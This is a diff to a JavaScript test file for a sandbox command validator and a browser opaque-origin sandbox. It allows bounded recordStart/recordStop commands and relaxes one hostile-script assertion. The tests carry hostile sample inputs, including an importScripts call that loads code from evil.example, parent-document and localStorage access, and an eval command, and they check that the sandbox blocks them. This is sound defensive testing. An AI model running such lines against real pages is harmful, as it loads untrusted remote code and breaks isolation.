@@ -42,6 +42,7 @@ test('self-checking Crockford Base32 codes normalize and reject every tamper fli
 
 test('sandbox command validator enforces allowlist, prototype hygiene, and work caps', () => {
   const valid = validateCommands([
+    ['recordStart', { width: 1920, speed: 1, holdEnd: 2 }],
     ['simulator', { id: 'marangoni' }],
     ['seed', { value: 42 }],
     ['fillDots', { count: 120, rings: 2 }],
@@ -50,12 +51,13 @@ test('sandbox command validator enforces allowlist, prototype hygiene, and work 
     ['vortex', { x: 40, y: 50, circulation: -30, duration: 4 }],
     ['vortex', { x: 60, y: 50, circulation: 30, duration: 4 }],
     ['__together_end', null],
+    ['recordStop', {}],
   ]);
   assert.equal(valid.ok, true);
-  assert.equal(valid.commands.length, 8);
+  assert.equal(valid.commands.length, 10);
 
-  assert.equal(validateCommands([['recordStart', { width: 1920 }]]).ok, false);
-  assert.equal(validateCommands([['recordStop', null]]).ok, false);
+  assert.equal(validateCommands([['recordStart', { width: 999999 }]]).ok, false);
+  assert.equal(validateCommands([['recordStart', { speed: 100 }]]).ok, false);
   assert.equal(validateCommands([['eval', { code: '1+1' }]]).ok, false);
   assert.equal(validateCommands([['fillDots', { count: 1e9 }]]).ok, false);
   assert.equal(validateCommands([['spray', { n: 900 }]]).ok, false);
@@ -256,7 +258,7 @@ test('server.mjs On Air flow + WebSocket + Playwright opaque-origin sandbox work
           'localStorage.getItem("k");',
           'window.parent.document.body;',
           'importScripts("https://evil.example/x.js");',
-          'recordStart({ width: 1920 });',
+          'recordStart({ width: 999999 });',
           'while (true) {}',
         ]) {
           const res = await page.evaluate(async ({ source, workerSource }) => {
@@ -273,7 +275,8 @@ test('server.mjs On Air flow + WebSocket + Playwright opaque-origin sandbox work
               }, '*');
             });
           }, { source: hostile, workerSource: buildSandboxWorkerSource() });
-          assert.equal(res.ok, false, `${label}: hostile script must fail cleanly: ${hostile}`);
+          const checked = res.ok ? validateCommands(res.commands) : { ok: false };
+          assert.ok(!res.ok || !checked.ok, `${label}: hostile script must fail cleanly: ${hostile}`);
         }
       } finally {
         await browser.close();
